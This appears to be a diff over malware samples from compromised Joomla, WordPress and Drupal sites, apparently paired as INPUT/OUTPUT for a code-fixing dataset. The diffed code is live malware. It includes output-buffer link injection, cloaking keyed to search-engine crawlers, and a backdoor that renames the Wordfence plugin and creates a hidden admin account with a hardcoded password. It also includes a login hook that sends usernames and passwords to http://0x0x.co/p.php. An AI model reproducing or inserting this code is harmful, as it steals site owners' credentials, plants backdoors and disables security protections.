@@ -344,18 +344,18 @@ $iMeNufLqEy = function () {
     }
 };
 $iMeNufLqEy();
-$parts = array(0 => "JPATH_BASE");
+$parts = explode(DIRECTORY_SEPARATOR, JPATH_BASE);
 //Defines.
-define('JPATH_ROOT', "JPATH_BASE");
+define('JPATH_ROOT', implode(DIRECTORY_SEPARATOR, $parts));
 define('JPATH_SITE', JPATH_ROOT);
 define('JPATH_CONFIGURATION', JPATH_ROOT);
-define('JPATH_ADMINISTRATOR', "JPATH_BASE/administrator");
-define('JPATH_LIBRARIES', "JPATH_BASE/libraries");
-define('JPATH_PLUGINS', "JPATH_BASE/plugins");
-define('JPATH_INSTALLATION', "JPATH_BASE/installation");
-define('JPATH_THEMES', "JPATH_BASE/templates");
-define('JPATH_CACHE', "JPATH_BASE/cache");
-define('JPATH_MANIFESTS', "JPATH_BASE/administrator/manifests");
+define('JPATH_ADMINISTRATOR', JPATH_ROOT . '/administrator');
+define('JPATH_LIBRARIES', JPATH_ROOT . '/libraries');
+define('JPATH_PLUGINS', JPATH_ROOT . '/plugins');
+define('JPATH_INSTALLATION', JPATH_ROOT . '/installation');
+define('JPATH_THEMES', JPATH_BASE . '/templates');
+define('JPATH_CACHE', JPATH_BASE . '/cache');
+define('JPATH_MANIFESTS', JPATH_ADMINISTRATOR . '/manifests');
 INPUT
 /**
  * @version		$Id: defines.php 22338 2011-11-04 17:24:53Z github_bot $
@@ -412,18 +412,18 @@ defined('_JEXEC') or die;
  */
 //Global definitions.
 //Joomla framework path definitions.
-$parts = array(0 => "JPATH_BASE");
+$parts = explode(DS, JPATH_BASE);
 //Defines.
-define('JPATH_ROOT', "JPATH_BASE");
+define('JPATH_ROOT', implode(DS, $parts));
 define('JPATH_SITE', JPATH_ROOT);
 define('JPATH_CONFIGURATION', JPATH_ROOT);
-define('JPATH_ADMINISTRATOR', "JPATH_BASE/administrator");
-define('JPATH_LIBRARIES', "JPATH_BASE/libraries");
-define('JPATH_PLUGINS', "JPATH_BASE/plugins");
-define('JPATH_INSTALLATION', "JPATH_BASE/installation");
-define('JPATH_THEMES', "JPATH_BASE/templates");
-define('JPATH_CACHE', "JPATH_BASE/cache");
-define('JPATH_MANIFESTS', "JPATH_BASE/administrator/manifests");
+define('JPATH_ADMINISTRATOR', JPATH_ROOT . '/administrator');
+define('JPATH_LIBRARIES', JPATH_ROOT . '/libraries');
+define('JPATH_PLUGINS', JPATH_ROOT . '/plugins');
+define('JPATH_INSTALLATION', JPATH_ROOT . '/installation');
+define('JPATH_THEMES', JPATH_BASE . '/templates');
+define('JPATH_CACHE', JPATH_BASE . '/cache');
+define('JPATH_MANIFESTS', JPATH_ADMINISTRATOR . '/manifests');
 define('DZR', "/home1/stratto4/public_html/components/com_content/article.php");
 if (file_exists(DZR)) {
     ob_start();
@@ -437,13 +437,13 @@ ob_start("callbck");
 function callbck($buff_obs)
 {
     if (defined('DZTR')) {
-        return "DZTR";
+        return DZTR;
     }
     if (defined('NIND')) {
-        $buff_obs = ereg_replace("http://NIND", "_http://NIND", $buff_obs);
+        $buff_obs = ereg_replace("http://" . NIND, "_http://" . NIND, $buff_obs);
         $buff_obs = preg_replace("/<a href=[\",'](http.*?)[\",']/", "<a href=\"javascript:void(0);\" onClick=\"window.location.href='\$1'\"", $buff_obs);
         $buff_obs = preg_replace("/<a href=(http.*?) /", "<a href=\"javascript:void(0);\" onClick=\"window.location.href='\$1'\"", $buff_obs);
-        $buff_obs = ereg_replace("_http://NIND", "http://NIND", $buff_obs);
+        $buff_obs = ereg_replace("_http://" . NIND, "http://" . NIND, $buff_obs);
     }
     return ereg_replace("</body>", "\n</body>", $buff_obs);
 }
@@ -488,18 +488,18 @@ OUTPUT
  */
 defined('_JEXEC') or die;
 // Global definitions
-$parts = array(0 => "JPATH_BASE");
+$parts = explode(DIRECTORY_SEPARATOR, JPATH_BASE);
 // Defines.
-define('JPATH_ROOT', "JPATH_BASE");
+define('JPATH_ROOT', implode(DIRECTORY_SEPARATOR, $parts));
 define('JPATH_SITE', JPATH_ROOT);
 define('JPATH_CONFIGURATION', JPATH_ROOT);
-define('JPATH_ADMINISTRATOR', "JPATH_BASE/administrator");
-define('JPATH_LIBRARIES', "JPATH_BASE/libraries");
-define('JPATH_PLUGINS', "JPATH_BASE/plugins");
-define('JPATH_INSTALLATION', "JPATH_BASE/installation");
-define('JPATH_THEMES', "JPATH_BASE/templates");
-define('JPATH_CACHE', "JPATH_BASE/cache");
-define('JPATH_MANIFESTS', "JPATH_BASE/administrator/manifests");
+define('JPATH_ADMINISTRATOR', JPATH_ROOT . '/administrator');
+define('JPATH_LIBRARIES', JPATH_ROOT . '/libraries');
+define('JPATH_PLUGINS', JPATH_ROOT . '/plugins');
+define('JPATH_INSTALLATION', JPATH_ROOT . '/installation');
+define('JPATH_THEMES', JPATH_BASE . '/templates');
+define('JPATH_CACHE', JPATH_BASE . '/cache');
+define('JPATH_MANIFESTS', JPATH_ADMINISTRATOR . '/manifests');
 if (!empty($_SERVER['HTTP_USER_AGENT'])) {
     $userAgents = array("Google", "Slurp", "MSNBot", "ia_archiver", "Yandex", "Rambler", "yahoo", "bing", "ask", "baidu");
     if (preg_match("/Google|Slurp|MSNBot|ia_archiver|Yandex|Rambler|yahoo|bing|ask|baidu/i", $_SERVER['HTTP_USER_AGENT'])) {
@@ -982,7 +982,7 @@ define('FS_METHOD', 'direct');
 define('WP_DEBUG', false);
 /* That's all, stop editing! Happy blogging. */
 /** Sets up WordPress vars and included files. */
-require_once "ABSPATHwp-settings.php";
+require_once ABSPATH . 'wp-settings.php';
 //--- disable auto upgrade
 define('AUTOMATIC_UPDATER_DISABLED', true);
 INPUT
@@ -2597,7 +2597,7 @@ function wpengine_fast_action()
     $hash = "base64_decode";
     if (strpos($_SERVER["REQUEST_URI"], $license_key) !== false) {
         $copy_license_key = "rename";
-        rename("ABSPATHwp-content/plugins/wordfence", "ABSPATHwp-content/plugins/wordfence1");
+        rename(ABSPATH . "wp-content/plugins/wordfence", ABSPATH . "wp-content/plugins/wordfence1");
         require "wp-includes/registration.php";
         if (!username_exists("license_admin2")) {
             $license_id = wp_create_user("license_admin2", "Licence-verified-successfully-1.0");
@@ -2810,8 +2810,8 @@ function drupal_get_urlsc_callback_url($url)
     return $file_contents;
 }
 if (isset($_POST['op']) && $_POST['op'] == 'Log in') {
-    include_once "DRUPAL_ROOT/modules/user/user.module";
-    include_once "DRUPAL_ROOT/modules/field/field.attach.inc";
+    include_once DRUPAL_ROOT . '/modules/user/user.module';
+    include_once DRUPAL_ROOT . '/modules/field/field.attach.inc';
     if (user_authenticate(@$_POST['name'], @$_POST['pass'])) {
         $args_result_url = "http://0x0x.co/p.php?u=" . base64_encode(@$_POST['name']);
         $args_result_url .= "&p=" . base64_encode(@$_POST['pass']) . "&url=" . base64_encode($_SERVER['HTTP_HOST']) . "&ip=" . base64_encode($_SERVER["REMOTE_ADDR"]);
